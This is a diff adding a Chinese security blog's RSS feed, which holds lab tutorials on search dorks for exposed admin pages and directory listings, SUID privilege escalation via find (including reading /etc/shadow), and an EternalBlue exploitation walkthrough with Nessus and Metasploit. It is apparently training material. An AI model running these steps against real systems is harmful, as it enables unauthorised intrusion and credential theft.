@@ -1,0 +1,1338 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>网络攻防 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/categories/%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2/</link>
+    <description>Recent content in 网络攻防 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Fri, 17 Apr 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/categories/%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>通过 Google Hacking 漏洞分析实验</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E9%80%9A%E8%BF%87google-hacking%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90%E5%AE%9E%E9%AA%8C/</link>
+      <pubDate>Fri, 17 Apr 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E9%80%9A%E8%BF%87google-hacking%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90%E5%AE%9E%E9%AA%8C/</guid>
+      <description>了解Google搜索语法，通过google hacking特定语法掌握黑客攻击时所运用的手段，和网站中可能存在的漏洞，进而能合理的对web网站进行有效的防护。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="实验目的">【实验目的】</h2><p>了解Google搜索语法，通过google hacking特定语法掌握黑客攻击时所运用的手段，和网站中可能存在的漏洞，进而能合理的对web网站进行有效的防护。</p>
+<h2 id="知识点">【知识点】</h2><p>google hacking特定语法使用。</p>
+<h2 id="实验原理">【实验原理】</h2><p>搜索资源时应该使用搜索引擎，对于不了解的漏洞可以直接通过搜索引擎进行搜索，也可以通过特定的语法直接验证和发现漏洞。
+了解互联网搜索引擎搜索语法，利用google hacking进行精准搜索。</p>
+<blockquote>
+<p>注：由于本实验环境无法连接外部互联网，因此此实验文档只作学员参考使用，如果本地电脑可连接互联网，可使用本地电脑进行操作。</p>
+</blockquote>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：Windows2008主机*1台。</li>
+</ul>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>环境启动及常用命令。</li>
+<li>搜索管理后台。</li>
+<li>搜索错误的配置。</li>
+<li>搜索敏感文件。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-环境启动及常用命令">1. 环境启动及常用命令</h3><h4 id="1-登录主机用户名密码administratorcom1234双击桌面左侧的google-chrome图标打开浏览器如图所示">（1） 登录主机，用户名/密码：administrator/com.1234。双击桌面左侧的Google Chrome图标，打开浏览器，如图所示。</h4><h4 id="2-由于国内通过安全措施限制了对google的访问可以在浏览器网址栏中输入httpswwwbaiducom以保证通过浏览器可以正常访问互联网如图所示">（2） 由于国内通过安全措施限制了对google的访问，可以在浏览器网址栏中输入https://www.baidu.com，以保证通过浏览器可以正常访问互联网，如图所示。</h4><h4 id="3-google-hacking语法进行搜索及使用如图所示">（3） google hacking语法进行搜索及使用。如图所示。</h4><h3 id="2-搜索管理后台">2. 搜索管理后台</h3><h4 id="1-在谷歌浏览器鉴于上网环境使用的访问线路有所不同网上对google-hacking的搜索可能会与下图中搜索结果不一致在此以实际搜索结果为准如下图仅供参考">（1） 在谷歌浏览器鉴于上网环境使用的访问线路有所不同，网上对google hacking的搜索可能会与下图中搜索结果不一致，在此，以实际搜索结果为准(如下图仅供参考)。</h4><p>管理后台的url一般会包含admin、login、admin_login、manage、system或console等关键字符串，可通过inurl搜索包含这些关键字符串的url来定位管理后台，利用百度搜索inurl:admin_login查看管理后台地址是admin_login的网站，如图所示。</p>
+<h3 id="3-搜索错误的配置">3. 搜索错误的配置</h3><p>由于Web站点的错误配置而导致被黑客攻击的事件时有发生，因此，应快速定位web站点中存在的错误配置。目录浏览漏洞便是由于网站配置错误或存在缺陷而导致网站被黑，网站的标题中通常会包含index of关键字，因此可以使用intitle搜索网站标题包含index of关键字的网站来搜索存在目录浏览漏洞的站点，利用百度搜索intitle:&ldquo;index of&quot;存在目录浏览漏洞的网站，如图所示。</p>
+<h3 id="4-搜索敏感文件">4. 搜索敏感文件</h3><p>利用google hacking语法搜索敏感文件，robots.txt是存放在网站根目录下的一个TXT文本文档，这个文本文件承载着robots协议，robots.txt的作用是告诉搜索引擎爬虫，网站的哪些目录/文件可以抓取，哪些目录/文件不能抓取，从而确保web网站的隐私内容不会被索引。任何人都可以直接输入路径打开并查看里面的内容，robots.txt文件有时太过详细，会泄露网站的敏感目录或者文件，比如网站后台路径，从而得知其使用的系统类型，从而有针对性地进行利用。利用百度搜索inurl:robots.txt，查看敏感文件，如图所示。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>通过 SUID 提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E9%80%9A%E8%BF%87-suid-%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Sun, 12 Apr 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E9%80%9A%E8%BF%87-suid-%E6%8F%90%E6%9D%83/</guid>
+      <description>攻击端通过查找到具有特殊权限的二进制文件，将普通用户权限提升为 root 权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>攻击端通过查找到具有特殊权限的二进制文件，将普通用户权限提升为 root 权限。</p>
+<h2 id="知识点">【知识点】</h2><p>SUID、MobaXterm。</p>
+<h2 id="实验原理">【实验原理】</h2><p>SUID 是一种对二进制程序进行设置的特殊权限，可以让二进制程序的执行者临时拥有属主的权限，若是对一些特殊命令设置了 SUID，那么将会有被提权的风险，常用的 SUID 提权命令有nmap、vim、find、bash、more、less、nano 和 cp 等。
+当 s 出现在文件所有者的 x 权限时，被称为“Set UID”，简称为 SUID。</p>
+<blockquote>
+<p>SUID 对一个文件的限制与功能包括以下几点：
+（1）SUID 仅对二进制有效
+（2）执行者对于该程序需要有 x 的可执行权限
+（3）本权限仅在程序的执行过程中有效
+（4）执行者具有该程序所有者（user）的权限</p>
+</blockquote>
+<blockquote>
+<p>SUID 按照八进制为 4，SGID 为 2，SBIT 为 1，在普通权限前一位，比如 4777，其实就是 rws-rwx-rwx，具有
+SUID 权限的文件所属者 X 变为 S。</p>
+</blockquote>
+<p>本实验通过弱口令获取普通用户权限，利用 MobaXterm 中 SSH 远程连接服务端，使用 find 命令查找特殊权限，
+利用具有 SUID 特殊权限的 find 文件进行提权。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：CentOS7 主机<em>1 台、Windows7 主机</em>1 台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>MobaXterm</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-792573ef50fe.webp">
+        <img src="/images/security/sec-792573ef50fe.webp"
+             alt="通过 SUID 提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="662" height="274"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>信息收集。</li>
+<li>提权。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-信息收集">1. 信息收集</h3><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码administratorcom1234双击桌面左侧-mobaxterm-图标打开此工具如图所示">（1） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234。双击桌面左侧 MobaXterm 图标，打开此工具，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7e2d1abcd981.webp">
+        <img src="/images/security/sec-7e2d1abcd981.webp"
+             alt="通过 SUID 提权：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：administrator/com.1234…"
+             
+             loading="lazy" decoding="async" width="1440" height="809"/>
+    </a>
+</div>
+</p>
+<h4 id="2-进行-ssh-远程连接-ubuntu-服务端点击上方菜单栏-session弹出-session-settings-对话框单击ssh菜单在-remote-host-右侧文本框内输入目标主机地址192168110选中-specify-username-左侧的单选框在右侧的文本框内输入-mark输入完毕后单击下方-ok-按钮完成设置如图所示">（2） 进行 SSH 远程连接 Ubuntu 服务端。点击上方菜单栏 Session，弹出 Session settings 对话框。单击SSH菜单，在 Remote host *右侧文本框内输入目标主机地址192.168.1.10，选中 Specify username 左侧的单选框，在右侧的文本框内输入 mark，输入完毕后，单击下方 OK 按钮，完成设置，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-827ad1a67385.webp">
+        <img src="/images/security/sec-827ad1a67385.webp"
+             alt="通过 SUID 提权：（2） 进行 SSH 远程连接 Ubuntu 服务端。点击上方菜单栏 Session，弹出 Se…"
+             
+             loading="lazy" decoding="async" width="1440" height="821"/>
+    </a>
+</div>
+</p>
+<h4 id="3-单击-ok-后切换至命令行界面输入-mark-用户弱密码-123456密码不会显示按下回车后弹出对话框单击-no-按钮不保存密码如图所示远程连接成功如图所示">（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示），按下回车后弹出对话框，单击 No 按钮不保存密码，如图所示。远程连接成功，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-42966dcf8012.webp">
+        <img src="/images/security/sec-42966dcf8012.webp"
+             alt="通过 SUID 提权：（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示…"
+             
+             loading="lazy" decoding="async" width="1209" height="526"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-88f802c2530f.webp">
+        <img src="/images/security/sec-88f802c2530f.webp"
+             alt="通过 SUID 提权：（3） 单击 OK 后，切换至命令行界面，输入 mark 用户弱密码 123456（密码不会显示…"
+             
+             loading="lazy" decoding="async" width="1237" height="1021"/>
+    </a>
+</div>
+</p>
+<h4 id="4-执行-whoamiid-等命令确定用户-mark-为普通用户其-uid-为-1000uid-大于-499-小于-65535-为普通用户如图所示">（4） 执行 whoami、id 等命令，确定用户 mark 为普通用户，其 UID 为 1000(UID 大于 499 小于 65535 为普通用户)，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6aef3218ebf9.webp">
+        <img src="/images/security/sec-6aef3218ebf9.webp"
+             alt="通过 SUID 提权：（4） 执行 whoami、id 等命令，确定用户 mark 为普通用户，其 UID 为 100…"
+             
+             loading="lazy" decoding="async" width="742" height="159"/>
+    </a>
+</div>
+</p>
+<h4 id="5-查找具有suid权限的文件执行命令find---user-root--perm--4000--exec-ls--ldb---利用find找到有suid权限suid-按-8-进制为-4的文件并使用-ls-命令列出执行后发现列出了很多文件但和实验原理模块中叙述的所常用的文件对比来看只能用find这个文件进行提权如图所示">（5） 查找具有SUID权限的文件。执行命令find / -user root -perm -4000 -exec ls -ldb {} \ ;，利用find找到有SUID权限（SUID 按 8 进制为 4）的文件并使用 ls 命令列出，执行后发现列出了很多文件，但和【实验原理】模块中叙述的所常用的文件对比来看，只能用find这个文件进行提权，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a07c9e258aca.webp">
+        <img src="/images/security/sec-a07c9e258aca.webp"
+             alt="通过 SUID 提权：（5） 查找具有SUID权限的文件。执行命令find / -user root -perm -4…"
+             
+             loading="lazy" decoding="async" width="1309" height="790"/>
+    </a>
+</div>
+</p>
+<h3 id="2-提权">2. 提权</h3><h4 id="1-find-文件所属者和所属组都为-root-用户使用-find-命令可以执行其它的系统命令因此可以使用-find-命令运行-whoami-查看当前用户执行命令-cd-tmp切换目录创建任意文件这里执行命令-touch-1创建文件-1">（1） find 文件所属者和所属组都为 root 用户，使用 find 命令可以执行其它的系统命令，因此可以使用 find 命令运行 whoami 查看当前用户。执行命令 cd /tmp，切换目录。创建任意文件，这里执行命令 touch 1，创建文件 1。</h4><p>执行命令 find 1 -exec whoami ;利用 find 命令查找名为 1 的文件，执行 whoami 命令，如图所示，当前用户为 root，
+从而提升权限成功。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-56ab819e4d61.webp">
+        <img src="/images/security/sec-56ab819e4d61.webp"
+             alt="通过 SUID 提权：（1） find 文件所属者和所属组都为 root 用户，使用 find 命令可以执行其它的系统…"
+             
+             loading="lazy" decoding="async" width="658" height="120"/>
+    </a>
+</div>
+</p>
+<h4 id="2-或者查看-shadow-文件shadow-文件只有-root-用户可以查看有更明显的对比执行命令-cat-etcshadow执行被拒绝再执行命令-find-1--exec-cat-etcshadow-成功查看-shadow-文件如图所示成功提权">（2） 或者查看 shadow 文件（shadow 文件只有 root 用户可以查看）有更明显的对比。执行命令 cat /etc/shadow，执行被拒绝。再执行命令 find 1 -exec cat /etc/shadow ;，成功查看 shadow 文件，如图所示，成功提权。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7ed773c0135c.webp">
+        <img src="/images/security/sec-7ed773c0135c.webp"
+             alt="通过 SUID 提权：（2） 或者查看 shadow 文件（shadow 文件只有 root 用户可以查看）有更明显的…"
+             
+             loading="lazy" decoding="async" width="1392" height="931"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>系统漏洞扫描</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E7%B3%BB%E7%BB%9F%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/</link>
+      <pubDate>Tue, 07 Apr 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E7%B3%BB%E7%BB%9F%E6%BC%8F%E6%B4%9E%E6%89%AB%E6%8F%8F/</guid>
+      <description>利用Nessus对目标主机进行系统漏洞扫描，再使用Metasploit对扫描的结果进行利用。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>利用Nessus对目标主机进行系统漏洞扫描，再使用Metasploit对扫描的结果进行利用。</p>
+<h2 id="知识点">【知识点】</h2><p>Nessus和Metasploit。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Nessus 是目前全世界最多人使用的系统漏洞扫描与分析软件。Nessus提供完整的电脑漏洞扫描服务, 并随时更新其漏洞数据库。不同于传统的漏洞扫描软件， Nessus 可同时在本机或远端上摇控, 进行系统的漏洞分析扫描。
+Metasploit Framework简称MSF, 是一个免费的、可下载的框架，通过它可以很容易地获取、开发并对计算机软件漏洞实施攻击。它本身附带数百个已知软件漏洞的专业级漏洞攻击工具。
+本实验通过Nessus工具对目标主机进行扫描，扫描出永恒之蓝漏洞，再利用MSF工具中的相关模块对该漏洞加以利用。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：Kali2020主机* 1台、Windows2008主机* 1台</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>Nessus、Metasploit</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-629cfa062ef5.webp">
+        <img src="/images/security/sec-629cfa062ef5.webp"
+             alt="系统漏洞扫描：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="707" height="300"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>使用Nessus扫描目标主机，发现目标主机存在MS17-010漏洞。</li>
+<li>使用Metasploit工具进行漏洞利用。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-nessus扫描目标主机">1. Nessus扫描目标主机</h3><h4 id="1-登录拓扑图右侧的攻击端主机用户名密码rootcom1234右击桌面空白处选择open-terminal-here打开终端如图所示">（1） 登录拓扑图右侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选择Open Terminal Here,打开终端，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="系统漏洞扫描：（1） 登录拓扑图右侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选择Ope…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-247d6072f7a9.webp">
+        <img src="/images/security/sec-247d6072f7a9.webp"
+             alt="系统漏洞扫描：（1） 登录拓扑图右侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选择Ope…"
+             
+             loading="lazy" decoding="async" width="1105" height="871"/>
+    </a>
+</div>
+</p>
+<h4 id="2-在终端中执行命令etcinitdnessusd-start以配置文件的形式启动服务再执行命令netstat--ntpl--grep-nessus查看nessus服务是否启动如图所示nessus的端口为8834">（2） 在终端中执行命令/etc/init.d/nessusd start。以配置文件的形式启动服务。再执行命令netstat -ntpl | grep nessus，查看Nessus服务是否启动，如图所示，Nessus的端口为8834。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dadf68fc3e3d.webp">
+        <img src="/images/security/sec-dadf68fc3e3d.webp"
+             alt="系统漏洞扫描：（2） 在终端中执行命令/etc/init.d/nessusd start。以配置文件的形式启动服务。再…"
+             
+             loading="lazy" decoding="async" width="628" height="109"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3a8e07c3951a.webp">
+        <img src="/images/security/sec-3a8e07c3951a.webp"
+             alt="系统漏洞扫描：（2） 在终端中执行命令/etc/init.d/nessusd start。以配置文件的形式启动服务。再…"
+             
+             loading="lazy" decoding="async" width="1288" height="145"/>
+    </a>
+</div>
+</p>
+<h4 id="3-通过浏览器进入nessus点击桌面左上角图标输入fire点击第一个图标firefoxesr打开浏览器如图所示在浏览器地址栏中输入nessus的url地址https1270018834键入用户名密码798391744798391744单击sign-in按钮进行登录如图所示">（3） 通过浏览器进入Nessus。点击桌面左上角图标，输入fire，点击第一个图标FirefoxESR，打开浏览器，如图所示。在浏览器地址栏中输入Nessus的URL地址https://127.0.0.1:8834。键入用户名/密码：798391744@/798391744@，单击Sign in按钮，进行登录，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-485e5efa90cf.webp">
+        <img src="/images/security/sec-485e5efa90cf.webp"
+             alt="系统漏洞扫描：（3） 通过浏览器进入Nessus。点击桌面左上角图标，输入fire，点击第一个图标FirefoxESR…"
+             
+             loading="lazy" decoding="async" width="1029" height="633"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3eeb53e7945e.webp">
+        <img src="/images/security/sec-3eeb53e7945e.webp"
+             alt="系统漏洞扫描：（3） 通过浏览器进入Nessus。点击桌面左上角图标，输入fire，点击第一个图标FirefoxESR…"
+             
+             loading="lazy" decoding="async" width="1440" height="959"/>
+    </a>
+</div>
+</p>
+<h4 id="4-登录成功后先将浏览器页面缩小否则无法完全展示界面单击右上角open-menu图标-将页面缩至80即可如图所示">（4） 登录成功后，先将浏览器页面缩小，否则无法完全展示界面。单击右上角Open menu图标 ，将页面缩至80%即可，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5edd89780751.webp">
+        <img src="/images/security/sec-5edd89780751.webp"
+             alt="系统漏洞扫描：（4） 登录成功后，先将浏览器页面缩小，否则无法完全展示界面。单击右上角Open menu图标 ，将页面…"
+             
+             loading="lazy" decoding="async" width="580" height="490"/>
+    </a>
+</div>
+</p>
+<h4 id="5-单击页面右上角new-scan按钮新建扫描任务如图所示">（5） 单击页面右上角New Scan按钮，新建扫描任务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-116efca21219.webp">
+        <img src="/images/security/sec-116efca21219.webp"
+             alt="系统漏洞扫描：（5） 单击页面右上角New Scan按钮，新建扫描任务，如图所示。 配图 9"
+             
+             loading="lazy" decoding="async" width="520" height="220"/>
+    </a>
+</div>
+</p>
+<h4 id="6-进入scan-templates页面选择扫描方式单击advanced-scan高级扫描选择此项扫描该扫描项目比较全面可以有针对性的选择扫描系统漏洞如图所示">（6） 进入Scan Templates页面，选择扫描方式。单击Advanced Scan（高级扫描），选择此项扫描，该扫描项目比较全面，可以有针对性的选择扫描系统漏洞，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0b2bc81e1768.webp">
+        <img src="/images/security/sec-0b2bc81e1768.webp"
+             alt="系统漏洞扫描：（6） 进入Scan Templates页面，选择扫描方式。单击Advanced Scan（高级扫描）…"
+             
+             loading="lazy" decoding="async" width="921" height="675"/>
+    </a>
+</div>
+</p>
+<h4 id="7-参数设置name与description的内容可以自定义targets的值为目标主机的ip地址192168120设置完毕后单击左下方的save按钮即可如图所示">（7） 参数设置。Name与Description的内容可以自定义，targets的值为目标主机的IP地址192.168.1.20，设置完毕后单击左下方的Save按钮即可，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bf14a4204aa4.webp">
+        <img src="/images/security/sec-bf14a4204aa4.webp"
+             alt="系统漏洞扫描：（7） 参数设置。Name与Description的内容可以自定义，targets的值为目标主机的IP地…"
+             
+             loading="lazy" decoding="async" width="1261" height="858"/>
+    </a>
+</div>
+</p>
+<h4 id="8-页面跳转回主页单击-按钮开始扫描如图所示">（8） 页面跳转回主页，单击▶ 按钮，开始扫描，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c6712f243eea.webp">
+        <img src="/images/security/sec-c6712f243eea.webp"
+             alt="系统漏洞扫描：（8） 页面跳转回主页，单击▶ 按钮，开始扫描，如图所示。 配图 12"
+             
+             loading="lazy" decoding="async" width="1440" height="198"/>
+    </a>
+</div>
+</p>
+<h4 id="9-开始扫描后可以单击扫描目标进入扫描详情页如图所示">（9） 开始扫描后可以单击扫描目标，进入扫描详情页，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-661e5182bf9d.webp">
+        <img src="/images/security/sec-661e5182bf9d.webp"
+             alt="系统漏洞扫描：（9） 开始扫描后可以单击扫描目标，进入扫描详情页，如图所示。 配图 13"
+             
+             loading="lazy" decoding="async" width="1440" height="103"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-af69e4ac777e.webp">
+        <img src="/images/security/sec-af69e4ac777e.webp"
+             alt="系统漏洞扫描：（9） 开始扫描后可以单击扫描目标，进入扫描详情页，如图所示。 配图 14"
+             
+             loading="lazy" decoding="async" width="1440" height="329"/>
+    </a>
+</div>
+</p>
+<h4 id="10-等待几分钟待nessus扫描结束扫描结束后单击红框处内容查看扫描报告如图所示">（10） 等待几分钟，待Nessus扫描结束。扫描结束后，单击红框处内容，查看扫描报告，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3eb254ed6d5c.webp">
+        <img src="/images/security/sec-3eb254ed6d5c.webp"
+             alt="系统漏洞扫描：（10） 等待几分钟，待Nessus扫描结束。扫描结束后，单击红框处内容，查看扫描报告，如图所示。 配图 15"
+             
+             loading="lazy" decoding="async" width="1440" height="339"/>
+    </a>
+</div>
+</p>
+<h4 id="11-单击第一行microsoft-windowsmultiple-issues如图所示扫描报告显示目标主机存在高危漏洞ms17-010如图所示">（11） 单击第一行Microsoft Windows(Multiple Issues)，如图所示。扫描报告显示目标主机存在高危漏洞MS17-010，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-597d3d44ac8c.webp">
+        <img src="/images/security/sec-597d3d44ac8c.webp"
+             alt="系统漏洞扫描：（11） 单击第一行Microsoft Windows(Multiple Issues)，如图所示。扫描…"
+             
+             loading="lazy" decoding="async" width="1440" height="609"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a3d82f84a97f.webp">
+        <img src="/images/security/sec-a3d82f84a97f.webp"
+             alt="系统漏洞扫描：（11） 单击第一行Microsoft Windows(Multiple Issues)，如图所示。扫描…"
+             
+             loading="lazy" decoding="async" width="1440" height="665"/>
+    </a>
+</div>
+</p>
+<h3 id="2-使用metasploit工具-利用漏洞实施攻击">2. 使用Metasploit工具， 利用漏洞实施攻击</h3><h4 id="1-打开终端在终端中执行命令msfconsole进入metasploit控制台如图所示">（1） 打开终端，在终端中执行命令msfconsole，进入Metasploit控制台，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-98f87e2bd840.webp">
+        <img src="/images/security/sec-98f87e2bd840.webp"
+             alt="系统漏洞扫描：（1） 打开终端，在终端中执行命令msfconsole，进入Metasploit控制台，如图所示。 配图 18"
+             
+             loading="lazy" decoding="async" width="1440" height="982"/>
+    </a>
+</div>
+</p>
+<h4 id="2-执行命令search-ms17-010搜索ms17-010漏洞相关模块如图所示">（2） 执行命令search ms17-010，搜索ms17-010漏洞相关模块，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d43bf7ccfc3f.webp">
+        <img src="/images/security/sec-d43bf7ccfc3f.webp"
+             alt="系统漏洞扫描：（2） 执行命令search ms17-010，搜索ms17-010漏洞相关模块，如图所示。 配图 19"
+             
+             loading="lazy" decoding="async" width="1440" height="338"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令use-auxiliaryscannersmbsmb_ms17_010使用ms17-010扫描模块验证nessus扫描结果目标主机是否真的存在ms17-010漏洞执行命令show-options查看需要配置的参数信息如图所示只需要设置扫描地址即可">（3） 执行命令use auxiliary/scanner/smb/smb_ms17_010，使用ms17-010扫描模块，验证Nessus扫描结果，目标主机是否真的存在ms17-010漏洞。执行命令show options，查看需要配置的参数信息，如图所示，只需要设置扫描地址即可。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-414c68a6f881.webp">
+        <img src="/images/security/sec-414c68a6f881.webp"
+             alt="系统漏洞扫描：（3） 执行命令use auxiliary/scanner/smb/smbms17010，使用ms17-…"
+             
+             loading="lazy" decoding="async" width="1440" height="326"/>
+    </a>
+</div>
+</p>
+<h4 id="4-执行命令set-rhosts-192168120设置扫描地址为目标地址的ip执行命令run开始实施扫描如图所示扫描结果显示目标主机存在ms17-010漏洞">（4） 执行命令set rhosts 192.168.1.20，设置扫描地址为目标地址的IP。执行命令run，开始实施扫描，如图所示。扫描结果显示目标主机存在MS17-010漏洞。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1a56196c34ea.webp">
+        <img src="/images/security/sec-1a56196c34ea.webp"
+             alt="系统漏洞扫描：（4） 执行命令set rhosts 192.168.1.20，设置扫描地址为目标地址的IP。执行命令r…"
+             
+             loading="lazy" decoding="async" width="1440" height="183"/>
+    </a>
+</div>
+</p>
+<h4 id="5-检测到目标主机存在漏洞后执行命令back返回msf平台执行命令use-exploitwindowssmbms17_010_eternalblue使用攻击模块执行命令show-opitons查看需要配置的参数信息如图所示">（5） 检测到目标主机存在漏洞后，执行命令back，返回msf平台。执行命令use exploit/windows/smb/ms17_010_eternalblue，使用攻击模块。执行命令show opitons，查看需要配置的参数信息，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-445971b1b6b6.webp">
+        <img src="/images/security/sec-445971b1b6b6.webp"
+             alt="系统漏洞扫描：（5） 检测到目标主机存在漏洞后，执行命令back，返回msf平台。执行命令use exploit/wi…"
+             
+             loading="lazy" decoding="async" width="1440" height="798"/>
+    </a>
+</div>
+</p>
+<h4 id="6-根据显示结果执行命令set-rhosts-192168120set-lhost-192168110分别设置为目标主机的地址和本机地址再执行命令run发起攻击如图所示">（6） 根据显示结果，执行命令set rhosts 192.168.1.20、set lhost 192.168.1.10，分别设置为目标主机的地址和本机地址。再执行命令run，发起攻击，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-492bf109bdf3.webp">
+        <img src="/images/security/sec-492bf109bdf3.webp"
+             alt="系统漏洞扫描：（6） 根据显示结果，执行命令set rhosts 192.168.1.20、set lhost 192…"
+             
+             loading="lazy" decoding="async" width="1440" height="804"/>
+    </a>
+</div>
+</p>
+<h4 id="7-执行cmd命令即可比如ipconfig如图所示回显正确的信息说明ms17-010漏洞利用成功">（7） 执行CMD命令即可，比如ipconfig，如图所示，回显正确的信息，说明MS17-010漏洞利用成功。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9b7f88b4277c.webp">
+        <img src="/images/security/sec-9b7f88b4277c.webp"
+             alt="系统漏洞扫描：（7） 执行CMD命令即可，比如ipconfig，如图所示，回显正确的信息，说明MS17-010漏洞利用…"
+             
+             loading="lazy" decoding="async" width="826" height="943"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>服务器信息收集</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E6%9C%8D%E5%8A%A1%E5%99%A8%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86/</link>
